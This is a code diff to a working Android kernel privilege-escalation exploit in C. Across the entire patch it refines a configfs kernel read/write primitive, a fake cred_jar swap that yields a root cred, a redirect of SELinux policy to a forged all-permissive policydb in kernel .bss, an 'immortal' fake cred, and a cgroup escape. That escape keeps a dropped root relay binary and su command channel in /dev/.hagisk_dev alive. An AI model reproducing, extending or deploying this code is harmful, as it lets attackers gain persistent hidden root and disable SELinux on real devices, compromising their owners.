@@ -20,6 +20,11 @@ ssize_t cfi_read_ret = -1;
 ssize_t cfi_read_slot_ret = -1;
 ssize_t cfi_owner_ret = -1;
 ssize_t cfi_restore_ret = -1;
+/* Set when a failed CFI stage could not put ashmem_misc.fops back.  A later
+ * attempt in the same boot would then open /dev/ashmem with f_op == NULL and
+ * any close() of that fd dies in filp_close -> CFI failure -> blackbox reboot
+ * (pstore 127s, target 0x30).  The supervisor must not retry in that state. */
+int cfi_restore_failed;
 uint64_t fops_before;
 uint64_t fops_after;
 int cfi_attempts;
@@ -53,21 +58,6 @@ int repair_fake_fops_llseek(int fd) {
           ok, wr, wr_errno, rd, rd_errno, (unsigned long long)after,
           (unsigned long long)llseek);
   return ok;
-}
-
-/* .read is sprayed as 0 so the PI-chain walk's rb_next() stops at the fake
- * fops table instead of descending into kernel .text (see put_fake_fops_table).
- * Once ashmem_misc.fops == fake_fops, restore configfs_read_file through the
- * bin-write primitive (needs only the intact .write slot). */
-int repair_fake_fops_read(int fd) {
-  uint64_t cfg_read = text_addr(CONFIGFS_READ_ITER);
-  uint64_t after = 0;
-  uintptr_t slot = fake_fops + FOPS_READ_OFF;
-  ssize_t wr = configfs_write_once(fd, slot, &cfg_read, sizeof(cfg_read));
-  ssize_t rd = configfs_read_once(fd, slot, &after, sizeof(after));
-  return wr == (ssize_t)sizeof(cfg_read) &&
-         rd == (ssize_t)sizeof(after) &&
-         after == cfg_read;
 }
 
 int restore_slide_boot_id(int fd) {
@@ -129,10 +119,6 @@ int restore_slide_boot_id(int fd) {
 #else
   return boot_id_restored;
 #endif
-}
-
-int install_child_root(int fd) {
-  return install_pipe_physrw(fd) && install_android_root(fd);
 }
 
 /* Tail of the service shm (must match sid_probe_shm's blob fields).  The shell
@@ -261,6 +247,14 @@ static void gid0_dbg(const char *fmt, ...);
  *   worker: setresuid(0)         -> live cred with the inherited domain
  * With unchanged ids neither syscall needs a capability, and both commits run
  * hkip_update_xid_root() on creds whose uid/gid bits are already set. */
+/* Two-phase cred_jar takeover.  NOTE: the fake cache's cpu_slab is only valid
+ * on CORE, so the global cred_jar must be restored ASAP after the worker's
+ * commit -- any other CPU allocating a cred inside the window walks a bogus
+ * per-cpu slab (kmem_cache_alloc freelist poison).  A per-cpu-freelist hijack
+ * would remove the race, but it requires READING the real cred_jar's internals
+ * (cpu_slab/offset/random), which HARDENED_USERCOPY forbids via the configfs
+ * read path (usercopy_abort on the 'kmem_cache' slab object, pstore 211s).
+ * So we keep the fake-jar swap and keep the window as tight as possible. */
 static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
   /* Must run on the same CPU the worker is pinned to (CORE): the fake cache's
    * cpu_slab is `fake_cpu_slab - __per_cpu_offset[cpu]`. */
@@ -675,6 +669,32 @@ static void hu_dbg_mark(int fd, const char *s) {
   }
 }
 
+/* Move this task out of the adbd service cgroup.
+ *
+ * On every USB reconfiguration init stops adbd with
+ * killProcessGroup(uid, adbd_pid), which SIGKILLs the whole
+ * /sys/fs/cgroup/uid_<uid>/pid_<adbd> subtree -- including a relay that only
+ * called setsid().  init itself lives in the root cgroup, and the root cgroup
+ * is not part of that subtree, so migrating there keeps the relay (and every
+ * accepted connection child) alive across unplug/replug. */
+static int cgroup_escape_self(void) {
+  char pidbuf[16];
+  int n = snprintf(pidbuf, sizeof(pidbuf), "%d", getpid());
+  if (n <= 0 || n >= (int)sizeof(pidbuf))
+    return 0;
+  int fd = open("/sys/fs/cgroup/cgroup.procs", O_WRONLY | O_CLOEXEC);
+  if (fd < 0)
+    return 0;
+  ssize_t w = write(fd, pidbuf, (size_t)n);
+  int err = errno;
+  close(fd);
+  if (w == n) {
+    return 1;
+  }
+  errno = err;
+  return 0;
+}
+
 static void hu_sock_pump(int srv_fd) {
   if (srv_fd < 0) return;
   for (;;) {
@@ -1043,8 +1063,11 @@ static int hvc3_page_held(int fd, uintptr_t va) {
   if (pfn >= 0x200000)
     return 0;
   uintptr_t page = vmemmap_runtime + pfn * STRUCT_PAGE_SIZE;
-  uint64_t mapping = kernel_read64(fd, page + 0x08);
-  uint64_t mr = kernel_read64(fd, page + 0x18);
+  /* v5.10 struct page: mapping@0x18, index@0x20, private@0x28,
+   * _mapcount@0x30 (u32), _refcount@0x34 (u32).  The old 0x08/0x18/0x1c
+   * offsets are the pre-5.10 layout and only ever matched by accident. */
+  uint64_t mapping = kernel_read64(fd, page + 0x18);
+  uint64_t mr = kernel_read64(fd, page + 0x30);
   uint32_t mapcount = (uint32_t)mr;
   uint32_t refcount = (uint32_t)(mr >> 32);
   return mapping == 0 && mapcount == 0xffffffffu && refcount >= 1 &&
@@ -1148,8 +1171,9 @@ static int hvc3_find_owned(struct hvc_rw *h, uintptr_t page_base,
   return found;
 }
 
-static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t page_base,
-                            const unsigned char *pdb, uint32_t init_type);
+static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
+                            uintptr_t page_base, const unsigned char *pdb,
+                            uint32_t init_type);
 
 int g_exp64_pid; /* set by api.c on child completion */
 
@@ -1217,8 +1241,31 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
     return;
   for (int g = 0; g < 64 && e && (uintptr_t)(e - tn) != L; g++) {
     uintptr_t T = (uintptr_t)e - tn;
+    /* Fast path: task_struct->pi_blocked_on is known to sit at +0x900 on
+     * this build.  Only fall back to the blind window when that slot does
+     * not hold our stamped waiter (saves ~120 hvc reads per task). */
+    uint64_t P = 0, tk = 0;
+    if (hvc_read_at(&h, T + 0x900, &P, 8) == 0 &&
+        P >= 0xffffff8000000000ULL && P < 0xffffffc000000000ULL &&
+        hvc_read_at(&h, (uintptr_t)P + 0x30, &tk, 8) == 0 && tk == ft) {
+      uint64_t zero = 0;
+      if (hvc_write_at(&h, T + 0x900, &zero, 8) == 0) {
+        uint64_t chk = 1;
+        hvc_read_at(&h, T + 0x900, &chk, 8);
+        if (!chk) {
+          pr_success("pi_clean: task %016llx pi_blocked_on@+0x%x nulled\n",
+                     (unsigned long long)T, 0x900);
+          nulled++;
+        }
+      }
+      if (hvc_read_at(&h, (uintptr_t)e, &e, 8) != 0)
+        break;
+      continue;
+    }
     for (int po = 0x818; po < 0xD00; po += 8) {
       uint64_t P = 0, tk = 0;
+      if (po == 0x900) /* already probed above */
+        continue;
       if (hvc_read_at(&h, T + po, &P, 8) != 0)
         break;
       if (P < 0xffffff8000000000ULL || P >= 0xffffffc000000000ULL)
@@ -1245,6 +1292,117 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
   pr_info("pi_clean: done nulled=%d\n", nulled);
 }
 
+/* -------------------------------------------------------------------------
+ * Persistent kernel scratch page.
+ *
+ * The fake policydb and the fabricated SELinux cred blob must NOT live in
+ * pages that are only pinned by a user process: every USB reconfiguration
+ * makes init kill adbd's whole process cgroup (pstore 267s: slub BUG in
+ * put_cred_rcu; pstore 73s: symtab_search UAF after the keeper died).  Both
+ * kernel pointers (selinux_state.policy, cred->security) then referenced
+ * freed/reused pages.
+ *
+ * Claim one all-zero page inside the kernel image .bss instead.  It belongs
+ * to the kernel image, is never reclaimed, and survives the keeper/worker.
+ *
+ * Layout of the claimed 4KB page:
+ *   0x000  struct selinux_policy fake head (first 8 bytes zero)
+ *   0x008  policydb header copy (0x800)
+ *   0x808  up to 12 permissive ebitmap nodes (12 * 0x40)
+ *   0xB40  fabricated task_security_struct (0x40)
+ *   0xF00  ownership magic
+ * ------------------------------------------------------------------------- */
+#define SCR_POLICY_OFF 0x000
+#define SCR_PDB_OFF    0x008
+#define SCR_NODES_OFF  0x808
+#define SCR_TSEC_OFF   0xB40
+#define SCR_MAGIC_OFF  0xF00
+#define SCR_MAGIC      0x5343525F44425031ULL
+
+static uintptr_t g_pdb_scratch;
+
+static int scr_page_ok(struct hvc_rw *h, uintptr_t va) {
+  uint64_t m = 0;
+  if (hvc_read64(h, va + SCR_MAGIC_OFF, &m) == 0 && m == SCR_MAGIC)
+    return 1;
+  static unsigned char z[0x1000];
+  if (hvc_read_at(h, va, z, sizeof(z)) != 0)
+    return 0;
+  for (size_t i = 0; i < sizeof(z); i++) {
+    if (z[i])
+      return 0;
+  }
+  return 1;
+}
+
+static uintptr_t hvc3_scratch(int fd) {
+  if (g_pdb_scratch)
+    return g_pdb_scratch;
+  struct hvc_rw h = { .fd = fd, .blk = (uintptr_t)~0ULL };
+  /* Preferred scratch: .bss pages that are alignment PADDING between two
+   * adrp-referenced objects (both neighbour pages referenced, this one not).
+   * Offline scan of the shipped image: a page with no adrp target can still
+   * lie INSIDE a large multi-page object (the old pick 0x42ed000 sat inside
+   * the object based at 0x42e8000 and was overwritten by lazy kernel init at
+   * ~310s -> security_compute_av NULL deref).  Isolated padding pages belong
+   * to no object, so the kernel never writes them.  Highest first. */
+  static const uintptr_t scr_prefer[] = {
+    0x42da000ULL, 0x42d1000ULL, 0x41ac000ULL,
+    0x41a5000ULL, 0x4196000ULL, 0x418e000ULL,
+  };
+  for (size_t i = 0; i < sizeof(scr_prefer) / sizeof(scr_prefer[0]); i++) {
+    uintptr_t va = canon_addr(KIMAGE_TEXT_BASE + scr_prefer[i]);
+    if (!scr_page_ok(&h, va))
+      continue;
+    usleep(500000);
+    if (!scr_page_ok(&h, va))
+      continue;
+    uint64_t m = SCR_MAGIC;
+    if (hvc_write_at(&h, va + SCR_MAGIC_OFF, &m, sizeof(m)) != 0)
+      continue;
+    g_pdb_scratch = va;
+    pr_success("hvc3: persistent scratch=%016llx (kernel .bss padding)\n",
+               (unsigned long long)va);
+    return va;
+  }
+  uintptr_t lo = canon_addr(KIMAGE_TEXT_BASE + DATA_DUMP_LO);
+  /* DATA_DUMP_HI is __bss_stop.  Start with the last page that ends at or
+   * before __bss_stop: the page containing __bss_stop itself may share its
+   * tail with whatever the linker/bootloader placed after the image (writing
+   * there panicked immediately in the first test). */
+  uintptr_t hi = canon_addr(KIMAGE_TEXT_BASE + DATA_DUMP_HI) & ~0xfffULL;
+  if (hi >= lo + 0x1000)
+    hi -= 0x1000;
+  /* Only look at the tail of .bss: highest chance of pure alignment padding,
+   * and we never touch the live selinux_state/avc pages. */
+  if (hi > lo + 0x200000)
+    lo = hi - 0x200000;
+  uintptr_t banned_avc =
+      canon_addr(KIMAGE_TEXT_BASE + SELINUX_AVC_OFF) & ~0xfffULL;
+  uintptr_t banned_state =
+      canon_addr(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF) & ~0xfffULL;
+  for (uintptr_t va = hi; va > lo; va -= 0x1000) {
+    if (va == banned_avc || va == banned_state)
+      continue;
+    if (!scr_page_ok(&h, va))
+      continue;
+    /* A kernel allocation could still touch it later; require it to stay
+     * untouched for 0.5s before claiming it. */
+    usleep(500000);
+    if (!scr_page_ok(&h, va))
+      continue;
+    uint64_t m = SCR_MAGIC;
+    if (hvc_write_at(&h, va + SCR_MAGIC_OFF, &m, sizeof(m)) != 0)
+      continue;
+    g_pdb_scratch = va;
+    pr_success("hvc3: persistent scratch=%016llx (kernel .bss)\n",
+               (unsigned long long)va);
+    return va;
+  }
+  pr_warning("hvc3: no persistent .bss scratch; held pages stay (UNSAFE)\n");
+  return 0;
+}
+
 /* Fake-policydb redirect (the WORKING real-permission path -- pool unregister
  * proven impossible on this boot).  Copies the policydb header (pool,
  * RO+readable) to our page, injects a DENSE permissive ebitmap (every primary
@@ -1254,7 +1412,12 @@ static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
 static void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
                               uint32_t init_type) {
   struct hvc_rw h = { .fd = fd, .blk = (uintptr_t)~0ULL };
-  uintptr_t fake = (page_base + 0x4000) & ~0xfffULL;
+  /* The redirect target is global for the whole kernel, so it must live in
+   * memory that no dead process can free.  Prefer the persistent .bss page. */
+  uintptr_t fake = hvc3_scratch(fd);
+  if (!fake) {
+    fake = (page_base + 0x4000) & ~0xfffULL;
+  }
   static unsigned char pdb[0x800];
   int rok = (hvc_read_at(&h, (uintptr_t)policy, pdb, 0x400) == 0) &&
             (hvc_read_at(&h, (uintptr_t)policy + 0x400, pdb + 0x400,
@@ -1305,7 +1468,7 @@ static void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
     }
     pr_info("hvc3: permissive node[%d] start=%u all-bits\n", i, nstart[i]);
   }
-  uintptr_t node_base = page_base + 0x2900;
+  uintptr_t node_base = fake + SCR_NODES_OFF;
   for (int i = 0; i < nn; i++) {
     unsigned char ebn[0x40];
     memset(ebn, 0, sizeof(ebn));
@@ -1360,7 +1523,7 @@ static void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
     pr_info("hvc3: avc flush rc=%d\n", fr);
     pr_success("hvc3: redirect live (nprim=%u nodes=%d ALL permissive)\n",
                nprim, nn);
-    hvc3_custom_ctx(&h, page_base, pdb, init_type);
+    hvc3_custom_ctx(&h, fake, page_base, pdb, init_type);
   }
 }
 
@@ -1386,14 +1549,23 @@ static void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
  * policydb = pdb + 8, device-verified via SVC_CTX_DEBUG dump):
  *   symtab[3] @ pdb+0x60 {htable, size@+0x68lo, nprim@+0x6c}
  *   sym_val_to_name[SYM_TYPES] @ pdb+0xf0 (points at the type-name ptrs) */
-static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t page_base,
-                            const unsigned char *pdb, uint32_t init_type) {
+static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
+                            uintptr_t page_base, const unsigned char *pdb,
+                            uint32_t init_type) {
   const char *name = getenv("SVC_CTX_NAME");
   if (!name) {
-    name = "ksu";
+    name = "off";
   }
   if (strcmp(name, "off") == 0) {
     pr_info("hvc3: ctx display disabled (SVC_CTX_NAME=off)\n");
+    return;
+  }
+  /* The display rename keeps a 30KB type-name array and its string in
+   * reclaimed held pages; that is exactly the lifetime bug we removed for
+   * the policydb.  Keep it opt-in and documented. */
+  if (!getenv("SVC_CTX_UNSAFE")) {
+    pr_warning("hvc3: ctx display needs SVC_CTX_UNSAFE=1 (page-backed vtn "
+               "array); staying off\n");
     return;
   }
   uint32_t nprim = 0;
@@ -1559,7 +1731,7 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t page_base,
   }
   /* fake policydb = fake+16; sym_val_to_name[SYM_TYPES] at policydb+0xe8 */
   uint64_t tv = (uint64_t)tabva;
-  uintptr_t fake = (page_base + 0x4000) & ~0xfffULL;
+  /* `fake` is passed in: the persistent .bss page when available. */
   /* --- symtab injection: make the new name resolve in context->sid -------
    * symtab_search @ffffffc0108f56c0 (disassembled):
    *   symtab = { node **table @0 ; u32 size @8 ; u32 nprim @12 ; u32 nel @16 }
@@ -2263,10 +2435,9 @@ int try_cfi_stage(void) {
         configfs_write_once(fd, fobj, &enc, sizeof(enc));
         uint64_t fake_jar = fcache;
         /* CRITICAL: no syscall/log/fsync between the swap and the restore.
-         * A pr_info+fsync here once widened the fake-jar window to
-         * milliseconds; a foreign thread allocating a cred (hwid.core)
-         * walked the fake cpu_slab from another CPU -> freelist poison ->
-         * kmem_cache_alloc Oops minutes later (pstore 243s). */
+         * A foreign thread allocating a cred (hwid.core) inside this window
+         * walks the fake cpu_slab from another CPU -> freelist poison ->
+         * kmem_cache_alloc Oops.  Keep the window minimal. */
         ssize_t sw = configfs_write_once(fd, canon_addr(CRED_JAR_SYM),
                                          &fake_jar, sizeof(fake_jar));
         errno = 0;
@@ -2354,8 +2525,6 @@ int try_cfi_stage(void) {
            * cred_jar cache for us and we only issue the two commits:
            *   r1 -> cred becomes fobj (parent then writes fobj->security)
            *   r2 -> live cred gets the inherited (shell) SELinux blob        */
-          const char *fi_w = getenv("SVC_FINAL_INIT");
-          int init_mode = fi_w && strcmp(fi_w, "0") != 0;
           int rs = 0;
           if (pshm) {
             /* tight poll: the fake-jar window is open from the parent's
@@ -2374,18 +2543,15 @@ int try_cfi_stage(void) {
                 for (int t = 0; t < 60000 && !pshm->gid_r2; t++)
                   usleep(50);
                 if (pshm->gid_r2) {
-                  /* In init-domain mode gid_r2 is only the parent's "fobj
-                   * now points at tsec" signal: issuing a second commit here
-                   * would call put_cred(fobj) and hand our skb page to
-                   * security_cred_free -> kfree.  Keep cred == fobj forever so
-                   * cred->security stays at the page we can rewrite. */
-                  if (init_mode) {
-                    rs = 1;
-                  } else {
-                    errno = 0;
-                    long r2 = syscall(SYS_setresuid, 0, 0, 0);
-                    rs = (r2 == 0);
-                  }
+                  /* Second commit: allocate a REAL cred from the restored
+                   * cred_jar.  prepare_creds() copies fobj (whose security now
+                   * points at our tsec template) into a genuine slab cred with
+                   * a genuine SELinux blob, so the live task no longer keeps a
+                   * page-backed cred/security.  put_cred(fobj) is harmless
+                   * because fobj->usage is pinned by the parent. */
+                  errno = 0;
+                  long r2 = syscall(SYS_setresuid, 0, 0, 0);
+                  rs = (r2 == 0);
                   pshm->gid_r2_done = 1;
                 }
               } else {
@@ -2461,27 +2627,48 @@ int try_cfi_stage(void) {
           fsync(1);
           const char *svc_fi = getenv("SVC_FINAL_INIT");
           int no_file_chan = svc_fi && strcmp(svc_fi, "0") != 0;
-          mkdir("/dev/.hagisk_dev", 0777);
-          chmod("/dev/.hagisk_dev", 0777);
-          {
-            extern const unsigned char embedded_hu_start[];
-            extern const unsigned char embedded_hu_end[];
-            size_t hu_sz = (size_t)(embedded_hu_end - embedded_hu_start);
-            if (hu_sz > 0) {
+          extern const unsigned char embedded_hu_start[];
+          extern const unsigned char embedded_hu_end[];
+          size_t hu_sz = (size_t)(embedded_hu_end - embedded_hu_start);
+          /* In SVC_FINAL_INIT=0 the relay runs in the inherited shell domain
+           * while hvc3 (which makes the policy permissive) is only installed
+           * by the parent AFTER this fork.  mkdir/open on /dev is denied until
+           * then, so retry for a few seconds instead of silently leaving hu
+           * undeployed (that made FINAL_INIT=0 look like a hang). */
+          int hu_ok = (hu_sz == 0);
+          int cg_ok = 0;
+          for (int attempt = 0; attempt < 50; attempt++) {
+            if (!cg_ok) {
+              cg_ok = cgroup_escape_self();
+            }
+            if (!hu_ok) {
+              mkdir("/dev/.hagisk_dev", 0777);
+              chmod("/dev/.hagisk_dev", 0777);
               int hfd = open("/dev/.hagisk_dev/hu",
                              O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0755);
               if (hfd >= 0) {
                 size_t hoff = 0;
                 while (hoff < hu_sz) {
-                  ssize_t hw = write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
+                  ssize_t hw =
+                      write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
                   if (hw <= 0) break;
                   hoff += (size_t)hw;
                 }
                 fchmod(hfd, 0755);
                 close(hfd);
+                struct stat st;
+                if (stat("/dev/.hagisk_dev/hu", &st) == 0 &&
+                    st.st_size == (off_t)hu_sz) {
+                  hu_ok = 1;
+                }
               }
             }
+            if (hu_ok && cg_ok)
+              break;
+            usleep(100000);
           }
+          pr_info("rootsvc: hu deploy ok=%d size=%zu cgroup_root=%d\n", hu_ok,
+                  hu_sz, cg_ok);
           if (!no_file_chan) {
             int mk = open("/dev/.hagisk_dev/su.cmd",
                           O_WRONLY | O_CREAT, 0666);
@@ -3343,7 +3530,13 @@ int try_cfi_stage(void) {
       if (sv && *sv) {
         svc_sid = (unsigned)strtoul(sv, NULL, 0);
       }
-      uintptr_t tsec = page_base + 0x2400;
+      /* The fabricated task_security_struct is referenced by cred->security.
+       * Keep it in the persistent .bss scratch too: even if the worker is
+       * SIGKILLed by init's adbd cgroup kill, this memory is never freed, so
+       * no put_cred_rcu -> security_cred_free -> kfree(page) can happen. */
+      uintptr_t scratch = hvc3_scratch(fd);
+      uintptr_t tsec = scratch ? (scratch + SCR_TSEC_OFF)
+                               : (page_base + 0x2400);
       /* SVC_FINAL_INIT=1: keep the fake blob (all u32 = svc_sid) as the final
        * cred->security instead of restoring the inherited shell blob, so the
        * relay/worker stay in that domain.  With svc_sid=73 this yields
@@ -3384,6 +3577,25 @@ int try_cfi_stage(void) {
       fsync(1);
       uint64_t tsp = (uint64_t)tsec;
       configfs_write_once(fd, fobj_p + 0x78, &tsp, sizeof(tsp));
+      /* Immortalize the fake cred: prepare_creds() below resets usage, but if
+       * anything kills this task before that, put_cred() must never reach
+       * security_cred_free()/kfree() on our blob. */
+      uint32_t immortal = 0x40000000u;
+      ssize_t iw = configfs_write_once(fd, fobj_p, &immortal,
+                                       sizeof(immortal));
+      if (iw != (ssize_t)sizeof(immortal) && scratch) {
+        /* Cannot pin the cred: fall back to the old held-page blob so kfree
+         * would at least hit a page (no better), and keep going. */
+        uintptr_t ptsec = page_base + 0x2400;
+        configfs_write_once(fd, ptsec, blob, sizeof(blob));
+        uint64_t pts = (uint64_t)ptsec;
+        configfs_write_once(fd, fobj_p + 0x78, &pts, sizeof(pts));
+        tsec = ptsec;
+        tsp = pts;
+        pr_warning("rootsvc: cred usage write failed -> page-tsec (UNSAFE)\n");
+      }
+      pr_info("rootsvc: tsec=%016llx immortal_usage=0x%x (write=%zd)\n",
+              (unsigned long long)tsec, immortal, (ssize_t)iw);
 
       /* Scan sidtab safely to obtain exact runtime SIDs */
       struct resolved_sids rs;
@@ -3419,26 +3631,46 @@ int try_cfi_stage(void) {
             configfs_write_once(fd, canon_addr(CRED_JAR_SYM), &rj, sizeof(rj));
             pr_success("rootsvc: fobj->security=tsec sid=%u (instant rj restore)\n",
                        svc_sid);
-            for (int t = 0; t < 2000 && !pshm->gid_r1_done; t++) {
-              usleep(5000);
+            for (int t = 0; t < 100000 && !pshm->gid_r1_done; t++) {
+              usleep(100);
             }
+            /* The r1 commit rewrote fobj via prepare_creds(): re-install both
+             * the sid blob and the immortal usage on the LIVE cred.  Only then
+             * may the worker be killed without a put_cred -> kfree(.bss). */
+            uint64_t tsp3 = (uint64_t)tsec;
+            configfs_write_once(fd, fobj_p + 0x78, &tsp3, sizeof(tsp3));
+            configfs_write_once(fd, fobj_p, &immortal, sizeof(immortal));
+            pr_success("rootsvc: live cred pinned tsec=%016llx usage=0x%x\n",
+                       (unsigned long long)tsec, immortal);
             pshm->gid_r2 = 1;
             for (int t = 0; t < 2000 && !pshm->gid_r2_done; t++) {
               usleep(5000);
             }
+            pr_info("rootsvc: init-mode r2 real-cred commit rs=%d uid=%u\n",
+                    (int)pshm->gid0_rs, (unsigned)pshm->gid0_uid);
           } else {
-            for (int t = 0; t < 2000 && !pshm->gid_r1_done; t++) {
-              usleep(5000);
+            /* Tight poll: the fake-jar window stays open until r1_done +
+             * restore; a foreign CPU allocating a cred here walks the fake
+             * cpu_slab and panics.  100us granularity, not 5ms. */
+            for (int t = 0; t < 100000 && !pshm->gid_r1_done; t++) {
+              usleep(100);
             }
             gid0_finish_fake_jar(fd, real_jar, (uintptr_t)orig_sec, fobj_p);
+            /* Same pin for the non-init mode: the r2 commit puts the old
+             * (page-backed) fobj cred, which must not reach kmem_cache_free. */
+            configfs_write_once(fd, fobj_p, &immortal, sizeof(immortal));
             pshm->gid_r2 = 1;
             for (int t = 0; t < 2000 && !pshm->gid_r2_done; t++) {
               usleep(5000);
             }
           }
-          pr_info("rootsvc: final security=%s (blob kept=%d)\n",
-                  keep_final_sid ? "page-tsec" : "orig",
-                  keep_final_sid ? 1 : 0);
+          pr_info("rootsvc: final security=%s (blob kept=%d, tsec=%016llx)\n",
+                  keep_final_sid
+                      ? (pshm->gid0_rs
+                             ? "real-blob"
+                             : (scratch ? "bss-tsec" : "page-tsec"))
+                      : "orig",
+                  keep_final_sid ? 1 : 0, (unsigned long long)tsec);
         }
         for (int t = 0; t < 1200 && !pshm->relay_ready; t++) {
           usleep(5000);
@@ -3594,25 +3826,50 @@ fail:
    * chain completion).  A step-4 ENOTTY with dirty=0 left the fake table
    * live -> vendor HAL opened /dev/ashmem -> try_module_get(garbage owner)
    * -> Oops panic (pstore 170s).  Restore whenever the chain landed. */
-  if (dirty || g_exp64_pid > 0) {
+  int restore_ok = !(dirty || g_exp64_pid > 0);
+  if (!restore_ok) {
     uint64_t original_fops_fail = canon_addr(ASHMEM_FOPS);
-    errno = 0;
-    cfi_restore_ret = configfs_write_once(
-        fd, misc_fops, &original_fops_fail, sizeof(original_fops_fail));
+    /* A single pwrite occasionally returns EINVAL after the failed chain
+     * (stale forged buffer); retry a few times before declaring poison. */
+    for (int i = 0; i < 3 && !restore_ok; i++) {
+      errno = 0;
+      cfi_restore_ret = configfs_write_once(
+          fd, misc_fops, &original_fops_fail, sizeof(original_fops_fail));
+      if (cfi_restore_ret == (ssize_t)sizeof(original_fops_fail)) {
+        restore_ok = 1;
+      } else {
+        usleep(1000);
+      }
+    }
     pr_warning("cfi fail-path restore misc_fops=%016zx <- %016llx ret=%zd "
-               "errno=%d\n", misc_fops,
-               (unsigned long long)original_fops_fail, cfi_restore_ret, errno);
-    if (can_read_back &&
-        cfi_restore_ret == (ssize_t)sizeof(original_fops_fail)) {
+               "errno=%d ok=%d\n", misc_fops,
+               (unsigned long long)original_fops_fail, cfi_restore_ret, errno,
+               restore_ok);
+    if (can_read_back && restore_ok) {
       uint64_t after_fail = 0;
       if (configfs_read_once(fd, misc_fops, &after_fail, sizeof(after_fail)) ==
           (ssize_t)sizeof(after_fail)) {
         fops_after = after_fail;
+        if (after_fail != original_fops_fail) {
+          restore_ok = 0;
+        }
       }
     }
+    /* Even on failure make the fake table itself harmless for any file that
+     * was opened while it was installed: a NULL owner makes try_module_get()
+     * a no-op (the old pstore 170s Oops). */
     uint64_t null_owner_fail = 0;
     cfi_owner_ret = configfs_write_once(
         fd, fake_fops, &null_owner_fail, sizeof(null_owner_fail));
+  }
+  if (!restore_ok) {
+    pr_warning("cfi restore failed: misc_fops left patched; no retry this "
+               "boot\n");
+    cfi_restore_failed = 1;
+    /* Hard stop: the cfi_thread loops until exploit_abort or success.  With
+     * misc_fops still patched, another iteration would open /dev/ashmem on a
+     * NULL/garbage f_op and die in filp_close (CFI -> blackbox reboot). */
+    atomic_store(&exploit_abort, 1);
   }
   SYSCHK(close(fd));
   return 0;
